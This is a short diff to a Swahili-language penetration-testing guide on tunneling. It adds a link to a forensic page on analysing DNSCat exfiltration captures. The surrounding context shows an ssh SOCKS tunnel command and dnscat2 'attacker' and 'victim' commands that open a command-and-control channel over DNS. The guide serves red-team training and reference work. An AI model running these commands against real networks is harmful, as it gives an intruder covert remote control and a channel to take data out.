@@ -676,6 +676,8 @@ ssh <user>@1.1.1.2 -C -c blowfish-cbc,arcfour -o CompressionLevel=9 -D 1080
 
 Dnscat2 huanzisha njia ya mawasiliano ya amri na udhibiti iliyosimbwa kwa njia fiche kupitia DNS; amri za seva na mteja hapa chini zinafuata matumizi yaliyorekodiwa.<sup>[[32]](#references)</sup>
 
+Ikiwa badala yake una rekodi ya **utoaji wa data wa DNSCat ambao haujasimbwa kwa njia fiche**, angalia [Uchanganuzi wa PCAP ya DNSCat na urejeshaji wa mtiririko](../generic-methodologies-and-resources/basic-forensic-methodology/pcap-inspection/dnscat-exfiltration.md). Mchakato huo wa uchunguzi wa kidijitali una mahitaji tofauti ya awali na yale ya kusanidi handaki lililosimbwa kwa njia fiche.
+
 ```bash
 attacker> ruby ./dnscat2.rb tunneldomain.com
 victim> ./dnscat2 tunneldomain.com
